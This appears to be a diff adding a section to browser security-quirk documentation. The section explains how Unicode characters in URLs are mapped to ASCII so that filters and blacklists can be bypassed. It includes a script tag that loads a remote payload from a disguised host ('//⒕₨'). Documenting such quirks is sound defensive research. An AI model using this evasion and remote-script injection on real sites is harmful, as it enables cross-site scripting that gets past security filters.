@@ -1,3 +1,19 @@
+Modern browsers often convert Unicode characters in URLs to a best-fit mapped ASCII pendant. This is often useful to bypass filters and black-lists and needs to be documented.
+
+**Example**
+```html
+This will send you to http://viii.org/
+<a href="//Ⅷ.org">CLICKME</a>
+```
+
+Note that this tick can be used form sub-domain, domain as well as the TLD.
+
+**Showcase**
+```html
+This will fetch payload from //14.rs
+<script src="//⒕₨"></script>
+``` 
+
 Firefox 39
 ===
 ```
